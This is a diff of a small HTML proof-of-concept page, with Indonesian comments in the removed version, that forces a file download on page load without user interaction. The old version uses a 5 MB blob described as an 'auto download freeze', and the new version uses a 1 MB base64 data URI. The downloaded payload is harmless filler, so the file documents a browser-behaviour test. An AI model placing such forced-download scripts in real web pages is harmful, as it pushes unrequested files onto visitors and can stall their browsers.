@@ -1,60 +1,26 @@
 <!DOCTYPE html>
-<html lang="id">
+<html>
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>PoC - Auto Download Freeze</title>
+<title>Auto Download Data URI</title>
 <script>
-// LANGSUNG jalan saat parser ketemu script ini
 (function () {
   try {
-    // 5 MB blob biar proses download agak lama dan UI bar sempat muncul
-    var size = 5 * 1024 * 1024;
-    var blob = new Blob(['x'.repeat(size)], { type: 'application/octet-stream' });
-    var url = URL.createObjectURL(blob);
-
     var a = document.createElement('a');
-    a.href = url;
-    a.download = 'auto-poc.bin';
+    a.href = 'data:application/octet-stream;base64,' + btoa('x'.repeat(1024 * 1024));
+    a.download = 'poc.bin';
     a.style.display = 'none';
-    document.body.appendChild(a);
+    (document.body || document.documentElement).appendChild(a);
     a.click();
     a.remove();
-
-    // Jangan revoke langsung, biar download sempat mulai
-    setTimeout(function () {
-      URL.revokeObjectURL(url);
-    }, 10000);
-
-    // Log sederhana ke console (kalau didukung)
-    console.log('[PoC] auto download triggered');
+    console.log('data-uri download triggered');
   } catch (e) {
-    console.log('[PoC] download error: ' + e.message);
+    console.log('error: ' + e.message);
   }
 })();
 </script>
-<style>
-  body { font-family: sans-serif; padding: 16px; background: #f5f5f5; }
-  .card { background: #fff; border-radius: 12px; padding: 16px; box-shadow: 0 1px 4px rgba(0,0,0,.1); }
-  .log { background: #111; color: #0f0; font-family: monospace; font-size: 12px; padding: 12px; border-radius: 8px; white-space: pre-wrap; word-break: break-all; }
-</style>
 </head>
 <body>
-
-<div class="card">
-  <h2>Auto Download Freeze PoC</h2>
-  <p>Download otomatis di-trigger dari &lt;head&gt; sebelum body dirender.</p>
-  <div class="log" id="log"></div>
-</div>
-
-<script>
-// Diagnostic setelah prompt/loop selesai
-document.getElementById('log').textContent =
-  'href: ' + location.href + '\n' +
-  'domain: ' + location.hostname + '\n' +
-  'referrer: ' + (document.referrer || 'empty') + '\n' +
-  'time: ' + new Date().toLocaleTimeString();
-</script>
-
+  <p>Auto download data URI test</p>
 </body>
 </html>
